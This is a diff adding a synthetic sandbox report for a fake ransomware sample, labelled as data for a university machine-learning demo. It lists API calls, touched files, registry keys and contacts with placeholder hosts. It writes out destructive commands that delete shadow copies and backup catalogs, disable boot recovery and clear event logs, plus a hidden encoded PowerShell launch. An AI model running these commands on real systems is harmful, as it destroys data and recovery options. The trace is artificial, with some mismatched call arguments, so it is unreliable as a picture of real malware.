@@ -1,0 +1,950 @@
+{
+  "info": {
+    "id": 15,
+    "score": 9.23,
+    "malscore": 9.23,
+    "duration": 121,
+    "machine": {
+      "name": "win10-sandbox",
+      "label": "synthetic"
+    }
+  },
+  "target": {
+    "file": {
+      "name": "syn-ran-0075.exe",
+      "sha256": "b72f088642d7a36aa384e0991b93ff910be467b9f2764101c7f8fc2907ba8f78",
+      "size": 2100185
+    }
+  },
+  "behavior": {
+    "processes": [
+      {
+        "process_id": 1015,
+        "process_name": "syn-ran-0075.exe",
+        "first_seen": 0.1,
+        "calls": [
+          {
+            "api": "Sleep",
+            "category": "system",
+            "timestamp": 2.437,
+            "arguments": {}
+          },
+          {
+            "api": "GetProcAddress",
+            "category": "system",
+            "timestamp": 3.711,
+            "arguments": {}
+          },
+          {
+            "api": "LoadLibraryExW",
+            "category": "system",
+            "timestamp": 4.1,
+            "arguments": {}
+          },
+          {
+            "api": "NtClose",
+            "category": "system",
+            "timestamp": 5.699,
+            "arguments": {}
+          },
+          {
+            "api": "GetLastError",
+            "category": "system",
+            "timestamp": 6.71,
+            "arguments": {}
+          },
+          {
+            "api": "NtClose",
+            "category": "system",
+            "timestamp": 7.135,
+            "arguments": {}
+          },
+          {
+            "api": "CreateToolhelp32Snapshot",
+            "category": "system",
+            "timestamp": 8.156,
+            "arguments": {}
+          },
+          {
+            "api": "GetDriveTypeW",
+            "category": "system",
+            "timestamp": 9.074,
+            "arguments": {}
+          },
+          {
+            "api": "FindFirstFileW",
+            "category": "system",
+            "timestamp": 10.415,
+            "arguments": {}
+          },
+          {
+            "api": "Process32FirstW",
+            "category": "process",
+            "timestamp": 10.87,
+            "arguments": {
+              "CommandLine": "powershell.exe -NoP -NonI -W Hidden -Enc C+iRRT7DlLNeWF9ngrqvV73M"
+            }
+          },
+          {
+            "api": "FindNextFileW",
+            "category": "system",
+            "timestamp": 11.236,
+            "arguments": {}
+          },
+          {
+            "api": "Process32NextW",
+            "category": "process",
+            "timestamp": 12.602,
+            "arguments": {
+              "CommandLine": "bcdedit.exe /set {default} recoveryenabled No"
+            }
+          },
+          {
+            "api": "CryptGenKey",
+            "category": "crypto",
+            "timestamp": 12.848,
+            "arguments": {
+              "Provider": "Microsoft Enhanced RSA and AES Cryptographic Provider"
+            }
+          },
+          {
+            "api": "CryptGenKey",
+            "category": "crypto",
+            "timestamp": 13.132,
+            "arguments": {
+              "Provider": "Microsoft Enhanced RSA and AES Cryptographic Provider"
+            }
+          },
+          {
+            "api": "CryptEncrypt",
+            "category": "crypto",
+            "timestamp": 14.09,
+            "arguments": {
+              "Provider": "Microsoft Enhanced RSA and AES Cryptographic Provider"
+            }
+          },
+          {
+            "api": "CryptAcquireContextW",
+            "category": "crypto",
+            "timestamp": 14.176,
+            "arguments": {
+              "Provider": "Microsoft Enhanced RSA and AES Cryptographic Provider"
+            }
+          },
+          {
+            "api": "ReadFile",
+            "category": "system",
+            "timestamp": 14.682,
+            "arguments": {}
+          },
+          {
+            "api": "NtCreateFile",
+            "category": "file",
+            "timestamp": 14.825,
+            "arguments": {
+              "FileName": "C:\\Users\\finance\\Documents\\budget_8.xlsx"
+            }
+          },
+          {
+            "api": "RegCreateKeyExW",
+            "category": "registry",
+            "timestamp": 15.38,
+            "arguments": {
+              "RegKey": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System\\LegalNoticeText"
+            }
+          },
+          {
+            "api": "RegSetValueExW",
+            "category": "registry",
+            "timestamp": 15.473,
+            "arguments": {
+              "RegKey": "HKCU\\Software\\alpha\\note_4"
+            }
+          },
+          {
+            "api": "RegCreateKeyExW",
+            "category": "registry",
+            "timestamp": 16.462,
+            "arguments": {
+              "RegKey": "HKCU\\Control Panel\\Desktop\\Wallpaper.5"
+            }
+          },
+          {
+            "api": "CloseHandle",
+            "category": "system",
+            "timestamp": 17.786,
+            "arguments": {}
+          },
+          {
+            "api": "Sleep",
+            "category": "system",
+            "timestamp": 18.531,
+            "arguments": {}
+          },
+          {
+            "api": "MoveFileWithProgressW",
+            "category": "file",
+            "timestamp": 20.388,
+            "arguments": {
+              "FileName": "E:\\Backup\\archive_14.zip"
+            }
+          },
+          {
+            "api": "Sleep",
+            "category": "system",
+            "timestamp": 21.563,
+            "arguments": {}
+          },
+          {
+            "api": "CloseHandle",
+            "category": "system",
+            "timestamp": 22.383,
+            "arguments": {}
+          },
+          {
+            "api": "FindNextFileW",
+            "category": "system",
+            "timestamp": 24.038,
+            "arguments": {}
+          },
+          {
+            "api": "GetDriveTypeW",
+            "category": "system",
+            "timestamp": 24.688,
+            "arguments": {}
+          },
+          {
+            "api": "CreateToolhelp32Snapshot",
+            "category": "system",
+            "timestamp": 26.475,
+            "arguments": {}
+          },
+          {
+            "api": "FindNextFileW",
+            "category": "system",
+            "timestamp": 27.707,
+            "arguments": {}
+          },
+          {
+            "api": "CryptExportKey",
+            "category": "crypto",
+            "timestamp": 29.197,
+            "arguments": {
+              "Provider": "Microsoft Enhanced RSA and AES Cryptographic Provider"
+            }
+          },
+          {
+            "api": "CryptStringToBinaryW",
+            "category": "crypto",
+            "timestamp": 30.933,
+            "arguments": {
+              "Provider": "Microsoft Enhanced RSA and AES Cryptographic Provider"
+            }
+          },
+          {
+            "api": "CryptExportKey",
+            "category": "crypto",
+            "timestamp": 32.482,
+            "arguments": {
+              "Provider": "Microsoft Enhanced RSA and AES Cryptographic Provider"
+            }
+          },
+          {
+            "api": "CryptEncrypt",
+            "category": "crypto",
+            "timestamp": 33.176,
+            "arguments": {
+              "Provider": "Microsoft Enhanced RSA and AES Cryptographic Provider"
+            }
+          },
+          {
+            "api": "WriteFile",
+            "category": "file",
+            "timestamp": 34.205,
+            "arguments": {
+              "FileName": "C:\\Windows\\Temp\\backup_3.log"
+            }
+          },
+          {
+            "api": "NtCreateFile",
+            "category": "file",
+            "timestamp": 35.151,
+            "arguments": {
+              "FileName": "C:\\Users\\carol\\AppData\\Local\\Temp\\~tmp_4.tmp"
+            }
+          },
+          {
+            "api": "NtWriteFile",
+            "category": "file",
+            "timestamp": 35.801,
+            "arguments": {
+              "FileName": "C:\\ProgramData\\shadowcopy_5.dat"
+            }
+          },
+          {
+            "api": "RegSetValueExW",
+            "category": "registry",
+            "timestamp": 37.78,
+            "arguments": {
+              "RegKey": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\files_6"
+            }
+          },
+          {
+            "api": "CreateProcessW",
+            "category": "process",
+            "timestamp": 39.25,
+            "arguments": {
+              "CommandLine": "cmd.exe /c wevtutil cl System"
+            }
+          },
+          {
+            "api": "CreateProcessW",
+            "category": "process",
+            "timestamp": 39.984,
+            "arguments": {
+              "CommandLine": "powershell.exe -NoP -NonI -W Hidden -Enc C+iRRT7DlLNeWF9ngrqvV73M"
+            }
+          },
+          {
+            "api": "Sleep",
+            "category": "system",
+            "timestamp": 41.437,
+            "arguments": {}
+          },
+          {
+            "api": "DeleteFileW",
+            "category": "file",
+            "timestamp": 41.965,
+            "arguments": {
+              "FileName": "C:\\Users\\carol\\AppData\\Local\\Temp\\~tmp_10.tmp"
+            }
+          },
+          {
+            "api": "DeleteFileW",
+            "category": "file",
+            "timestamp": 42.019,
+            "arguments": {
+              "FileName": "C:\\ProgramData\\shadowcopy_11.dat"
+            }
+          },
+          {
+            "api": "FindNextFileW",
+            "category": "system",
+            "timestamp": 42.913,
+            "arguments": {}
+          },
+          {
+            "api": "GetFileAttributesW",
+            "category": "system",
+            "timestamp": 44.405,
+            "arguments": {}
+          },
+          {
+            "api": "GetLogicalDrives",
+            "category": "system",
+            "timestamp": 45.017,
+            "arguments": {}
+          },
+          {
+            "api": "NtQueryInformationProcess",
+            "category": "process",
+            "timestamp": 45.788,
+            "arguments": {
+              "CommandLine": "bcdedit.exe /set {default} recoveryenabled No"
+            }
+          },
+          {
+            "api": "BCryptOpenAlgorithmProvider",
+            "category": "crypto",
+            "timestamp": 47.148,
+            "arguments": {
+              "Provider": "Microsoft Enhanced RSA and AES Cryptographic Provider"
+            }
+          },
+          {
+            "api": "CryptGenKey",
+            "category": "crypto",
+            "timestamp": 47.235,
+            "arguments": {
+              "Provider": "Microsoft Enhanced RSA and AES Cryptographic Provider"
+            }
+          },
+          {
+            "api": "CryptAcquireContextW",
+            "category": "crypto",
+            "timestamp": 48.384,
+            "arguments": {
+              "Provider": "Microsoft Enhanced RSA and AES Cryptographic Provider"
+            }
+          },
+          {
+            "api": "ReadFile",
+            "category": "system",
+            "timestamp": 49.544,
+            "arguments": {}
+          },
+          {
+            "api": "CreateFileW",
+            "category": "file",
+            "timestamp": 50.311,
+            "arguments": {
+              "FileName": "\\\\fileserver\\hr\\contract_5.pdf"
+            }
+          },
+          {
+            "api": "ReadFile",
+            "category": "system",
+            "timestamp": 50.367,
+            "arguments": {}
+          },
+          {
+            "api": "WriteFile",
+            "category": "file",
+            "timestamp": 52.11,
+            "arguments": {
+              "FileName": "C:\\Users\\alice\\Desktop\\invoice_7.docx"
+            }
+          },
+          {
+            "api": "WriteFile",
+            "category": "file",
+            "timestamp": 53.909,
+            "arguments": {
+              "FileName": "D:\\Shares\\finance\\Q4_report_8.xlsx"
+            }
+          },
+          {
+            "api": "CreateProcessW",
+            "category": "process",
+            "timestamp": 54.37,
+            "arguments": {
+              "CommandLine": "vssadmin.exe delete shadows /all /quiet"
+            }
+          },
+          {
+            "api": "RegSetValueExW",
+            "category": "registry",
+            "timestamp": 54.994,
+            "arguments": {
+              "RegKey": "HKCU\\Control Panel\\Desktop\\Wallpaper"
+            }
+          },
+          {
+            "api": "Sleep",
+            "category": "system",
+            "timestamp": 56.152,
+            "arguments": {}
+          },
+          {
+            "api": "Sleep",
+            "category": "system",
+            "timestamp": 57.435,
+            "arguments": {}
+          },
+          {
+            "api": "CreateProcessW",
+            "category": "process",
+            "timestamp": 57.627,
+            "arguments": {
+              "CommandLine": "powershell.exe -NoP -NonI -W Hidden -Enc C+iRRT7DlLNeWF9ngrqvV73M"
+            }
+          },
+          {
+            "api": "CloseHandle",
+            "category": "system",
+            "timestamp": 57.861,
+            "arguments": {}
+          },
+          {
+            "api": "CloseHandle",
+            "category": "system",
+            "timestamp": 58.351,
+            "arguments": {}
+          },
+          {
+            "api": "WNetAddConnection2W",
+            "category": "network",
+            "timestamp": 60.051,
+            "arguments": {
+              "HostName": "pay-1.restore-mail.example",
+              "IpAddress": "192.0.2.176",
+              "Port": 80
+            }
+          },
+          {
+            "api": "FindNextFileW",
+            "category": "system",
+            "timestamp": 60.52,
+            "arguments": {}
+          },
+          {
+            "api": "FindNextFileW",
+            "category": "system",
+            "timestamp": 61.024,
+            "arguments": {}
+          },
+          {
+            "api": "CryptAcquireContextW",
+            "category": "crypto",
+            "timestamp": 61.675,
+            "arguments": {
+              "Provider": "Microsoft Enhanced RSA and AES Cryptographic Provider"
+            }
+          },
+          {
+            "api": "CryptAcquireContextW",
+            "category": "crypto",
+            "timestamp": 63.113,
+            "arguments": {
+              "Provider": "Microsoft Enhanced RSA and AES Cryptographic Provider"
+            }
+          },
+          {
+            "api": "CryptAcquireContextW",
+            "category": "crypto",
+            "timestamp": 63.265,
+            "arguments": {
+              "Provider": "Microsoft Enhanced RSA and AES Cryptographic Provider"
+            }
+          },
+          {
+            "api": "CreateFileW",
+            "category": "file",
+            "timestamp": 65.168,
+            "arguments": {
+              "FileName": "D:\\Shares\\legal\\case_12.docx"
+            }
+          },
+          {
+            "api": "CreateFileW",
+            "category": "file",
+            "timestamp": 67.042,
+            "arguments": {
+              "FileName": "C:\\Users\\erin\\Documents\\budget_13.xlsx"
+            }
+          },
+          {
+            "api": "NtWriteFile",
+            "category": "file",
+            "timestamp": 68.065,
+            "arguments": {
+              "FileName": "E:\\Backup\\archive_14.zip"
+            }
+          },
+          {
+            "api": "VirtualAllocEx",
+            "category": "process",
+            "timestamp": 69.981,
+            "arguments": {
+              "CommandLine": "bcdedit.exe /set {default} recoveryenabled No"
+            }
+          },
+          {
+            "api": "DeleteFileW",
+            "category": "file",
+            "timestamp": 70.6,
+            "arguments": {
+              "FileName": "C:\\Users\\erin\\Documents\\contract_16.pdf"
+            }
+          },
+          {
+            "api": "Sleep",
+            "category": "system",
+            "timestamp": 71.11,
+            "arguments": {}
+          },
+          {
+            "api": "Sleep",
+            "category": "system",
+            "timestamp": 72.928,
+            "arguments": {}
+          },
+          {
+            "api": "CloseHandle",
+            "category": "system",
+            "timestamp": 73.2,
+            "arguments": {}
+          },
+          {
+            "api": "MoveFileWithProgressW",
+            "category": "file",
+            "timestamp": 73.446,
+            "arguments": {
+              "FileName": "C:\\Users\\carol\\Pictures\\family_20.jpg"
+            }
+          },
+          {
+            "api": "DeleteFileW",
+            "category": "file",
+            "timestamp": 74.864,
+            "arguments": {
+              "FileName": "C:\\Users\\public\\Documents\\contract_21.pdf"
+            }
+          },
+          {
+            "api": "MoveFileWithProgressW",
+            "category": "file",
+            "timestamp": 75.859,
+            "arguments": {
+              "FileName": "D:\\Shares\\legal\\case_22.docx"
+            }
+          },
+          {
+            "api": "DeleteFileW",
+            "category": "file",
+            "timestamp": 77.559,
+            "arguments": {
+              "FileName": "C:\\Users\\finance\\AppData\\Local\\Temp\\~tmp_1.tmp"
+            }
+          },
+          {
+            "api": "FindFirstFileW",
+            "category": "system",
+            "timestamp": 79.231,
+            "arguments": {}
+          },
+          {
+            "api": "FindFirstFileW",
+            "category": "system",
+            "timestamp": 79.389,
+            "arguments": {}
+          },
+          {
+            "api": "FindFirstFileW",
+            "category": "system",
+            "timestamp": 80.651,
+            "arguments": {}
+          },
+          {
+            "api": "FindNextFileW",
+            "category": "system",
+            "timestamp": 81.661,
+            "arguments": {}
+          },
+          {
+            "api": "FindFirstFileW",
+            "category": "system",
+            "timestamp": 83.264,
+            "arguments": {}
+          },
+          {
+            "api": "CryptEncrypt",
+            "category": "crypto",
+            "timestamp": 83.481,
+            "arguments": {
+              "Provider": "Microsoft Enhanced RSA and AES Cryptographic Provider"
+            }
+          },
+          {
+            "api": "CryptStringToBinaryW",
+            "category": "crypto",
+            "timestamp": 84.892,
+            "arguments": {
+              "Provider": "Microsoft Enhanced RSA and AES Cryptographic Provider"
+            }
+          },
+          {
+            "api": "CryptStringToBinaryW",
+            "category": "crypto",
+            "timestamp": 85.072,
+            "arguments": {
+              "Provider": "Microsoft Enhanced RSA and AES Cryptographic Provider"
+            }
+          },
+          {
+            "api": "CryptEncrypt",
+            "category": "crypto",
+            "timestamp": 86.819,
+            "arguments": {
+              "Provider": "Microsoft Enhanced RSA and AES Cryptographic Provider"
+            }
+          },
+          {
+            "api": "CryptEncrypt",
+            "category": "crypto",
+            "timestamp": 87.149,
+            "arguments": {
+              "Provider": "Microsoft Enhanced RSA and AES Cryptographic Provider"
+            }
+          },
+          {
+            "api": "CryptAcquireContextW",
+            "category": "crypto",
+            "timestamp": 87.356,
+            "arguments": {
+              "Provider": "Microsoft Enhanced RSA and AES Cryptographic Provider"
+            }
+          },
+          {
+            "api": "CryptEncrypt",
+            "category": "crypto",
+            "timestamp": 87.662,
+            "arguments": {
+              "Provider": "Microsoft Enhanced RSA and AES Cryptographic Provider"
+            }
+          },
+          {
+            "api": "NtCreateFile",
+            "category": "file",
+            "timestamp": 88.399,
+            "arguments": {
+              "FileName": "C:\\ProgramData\\shadowcopy_14.dat"
+            }
+          },
+          {
+            "api": "CreateFileW",
+            "category": "file",
+            "timestamp": 89.694,
+            "arguments": {
+              "FileName": "C:\\Windows\\Temp\\backup_15.log"
+            }
+          },
+          {
+            "api": "ShellExecuteW",
+            "category": "process",
+            "timestamp": 90.492,
+            "arguments": {
+              "CommandLine": "powershell.exe -NoP -NonI -W Hidden -Enc C+iRRT7DlLNeWF9ngrqvV73M"
+            }
+          },
+          {
+            "api": "SystemParametersInfoW",
+            "category": "system",
+            "timestamp": 90.586,
+            "arguments": {}
+          },
+          {
+            "api": "Sleep",
+            "category": "system",
+            "timestamp": 91.845,
+            "arguments": {}
+          },
+          {
+            "api": "RegSetValueExW",
+            "category": "registry",
+            "timestamp": 92.656,
+            "arguments": {
+              "RegKey": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\alpha_2"
+            }
+          },
+          {
+            "api": "Sleep",
+            "category": "system",
+            "timestamp": 93.38,
+            "arguments": {}
+          },
+          {
+            "api": "RegSetValueExW",
+            "category": "registry",
+            "timestamp": 95.165,
+            "arguments": {
+              "RegKey": "HKCU\\Software\\alpha\\note_4"
+            }
+          },
+          {
+            "api": "DeleteFileW",
+            "category": "file",
+            "timestamp": 95.666,
+            "arguments": {
+              "FileName": "C:\\Users\\alice\\Desktop\\invoice_7.docx"
+            }
+          },
+          {
+            "api": "DeleteFileW",
+            "category": "file",
+            "timestamp": 97.531,
+            "arguments": {
+              "FileName": "D:\\Shares\\finance\\Q4_report_8.xlsx"
+            }
+          },
+          {
+            "api": "NtQueryInformationProcess",
+            "category": "process",
+            "timestamp": 98.355,
+            "arguments": {
+              "CommandLine": "wbadmin.exe delete catalog -quiet"
+            }
+          },
+          {
+            "api": "GetVolumeInformationW",
+            "category": "system",
+            "timestamp": 99.231,
+            "arguments": {}
+          },
+          {
+            "api": "FindFirstFileW",
+            "category": "system",
+            "timestamp": 100.919,
+            "arguments": {}
+          },
+          {
+            "api": "IsDebuggerPresent",
+            "category": "system",
+            "timestamp": 101.008,
+            "arguments": {}
+          },
+          {
+            "api": "CryptGenKey",
+            "category": "crypto",
+            "timestamp": 102.461,
+            "arguments": {
+              "Provider": "Microsoft Enhanced RSA and AES Cryptographic Provider"
+            }
+          },
+          {
+            "api": "CryptExportKey",
+            "category": "crypto",
+            "timestamp": 103.791,
+            "arguments": {
+              "Provider": "Microsoft Enhanced RSA and AES Cryptographic Provider"
+            }
+          },
+          {
+            "api": "CryptEncrypt",
+            "category": "crypto",
+            "timestamp": 105.262,
+            "arguments": {
+              "Provider": "Microsoft Enhanced RSA and AES Cryptographic Provider"
+            }
+          },
+          {
+            "api": "ReadFile",
+            "category": "system",
+            "timestamp": 105.651,
+            "arguments": {}
+          },
+          {
+            "api": "ReadFile",
+            "category": "system",
+            "timestamp": 106.759,
+            "arguments": {}
+          },
+          {
+            "api": "ReadFile",
+            "category": "system",
+            "timestamp": 107.376,
+            "arguments": {}
+          },
+          {
+            "api": "SystemParametersInfoW",
+            "category": "system",
+            "timestamp": 108.052,
+            "arguments": {}
+          },
+          {
+            "api": "CloseHandle",
+            "category": "system",
+            "timestamp": 109.054,
+            "arguments": {}
+          }
+        ]
+      }
+    ],
+    "summary": {
+      "files": [
+        "C:\\Users\\finance\\Documents\\README_RESTORE_1.txt",
+        "C:\\Users\\bob\\Desktop\\invoice_2.docx",
+        "D:\\Shares\\finance\\Q2_report_3.xlsx",
+        "C:\\Users\\bob\\Pictures\\photo_4.jpg",
+        "\\\\fileserver\\hr\\contract_5.pdf",
+        "C:\\Users\\bob\\Documents\\README_RESTORE_6.txt",
+        "C:\\Users\\alice\\Desktop\\invoice_7.docx",
+        "D:\\Shares\\finance\\Q4_report_8.xlsx",
+        "C:\\Users\\carol\\Pictures\\photo_9.jpg",
+        "\\\\fileserver\\hr\\contract_10.pdf",
+        "C:\\Users\\alice\\Documents\\contract_1.pdf",
+        "D:\\Shares\\legal\\case_2.docx",
+        "C:\\Users\\alice\\Documents\\budget_3.xlsx",
+        "E:\\Backup\\archive_4.zip",
+        "C:\\Users\\dave\\Pictures\\family_5.jpg",
+        "C:\\Users\\bob\\Documents\\contract_6.pdf",
+        "D:\\Shares\\legal\\case_7.docx",
+        "C:\\Users\\finance\\Documents\\budget_8.xlsx",
+        "E:\\Backup\\archive_9.zip",
+        "C:\\Users\\finance\\Pictures\\family_10.jpg",
+        "C:\\Users\\carol\\Documents\\contract_11.pdf",
+        "D:\\Shares\\legal\\case_12.docx",
+        "C:\\Users\\erin\\Documents\\budget_13.xlsx",
+        "E:\\Backup\\archive_14.zip",
+        "C:\\Users\\erin\\Pictures\\family_15.jpg",
+        "C:\\Users\\erin\\Documents\\contract_16.pdf",
+        "D:\\Shares\\legal\\case_17.docx",
+        "C:\\Users\\hr\\Documents\\budget_18.xlsx",
+        "E:\\Backup\\archive_19.zip",
+        "C:\\Users\\carol\\Pictures\\family_20.jpg",
+        "C:\\Users\\public\\Documents\\contract_21.pdf",
+        "D:\\Shares\\legal\\case_22.docx"
+      ],
+      "keys": [
+        "HKCU\\Control Panel\\Desktop\\Wallpaper",
+        "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\alpha_2",
+        "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System\\LegalNoticeText",
+        "HKCU\\Software\\alpha\\note_4",
+        "HKCU\\Control Panel\\Desktop\\Wallpaper.5",
+        "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\files_6",
+        "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System\\LegalNoticeText.7",
+        "HKCU\\Software\\beta\\note_8"
+      ],
+      "mutexes": [
+        "Global\\ransomware_15"
+      ],
+      "executed_commands": [
+        "vssadmin.exe delete shadows /all /quiet",
+        "bcdedit.exe /set {default} recoveryenabled No",
+        "wbadmin.exe delete catalog -quiet",
+        "cmd.exe /c wevtutil cl System",
+        "powershell.exe -NoP -NonI -W Hidden -Enc C+iRRT7DlLNeWF9ngrqvV73M"
+      ]
+    }
+  },
+  "network": {
+    "dns": [
+      {
+        "request": "pay-1.restore-mail.example",
+        "type": "A",
+        "answers": [
+          {
+            "data": "192.0.2.176"
+          },
+          {
+            "data": "198.51.100.216"
+          }
+        ]
+      },
+      {
+        "request": "portal-2.unlock-alpha.example",
+        "type": "A",
+        "answers": [
+          {
+            "data": "192.0.2.176"
+          },
+          {
+            "data": "198.51.100.216"
+          }
+        ]
+      }
+    ],
+    "http": [
+      {
+        "host": "pay-1.restore-mail.example",
+        "uri": "https://pay-1.restore-mail.example/download",
+        "method": "GET"
+      }
+    ],
+    "hosts": [
+      "192.0.2.176",
+      "198.51.100.216"
+    ],
+    "tcp": [
+      {
+        "dst": "192.0.2.176:80",
+        "dport": 80
+      }
+    ]
+  },
+  "metadata": {
+    "synthetic": true,
+    "family": "ransomware",
+    "disclaimer": "SYNTHETIC DATA - NOT REAL MALWARE. Generated for a university ML demo. No executable content is produced or executed."
+  }
+}
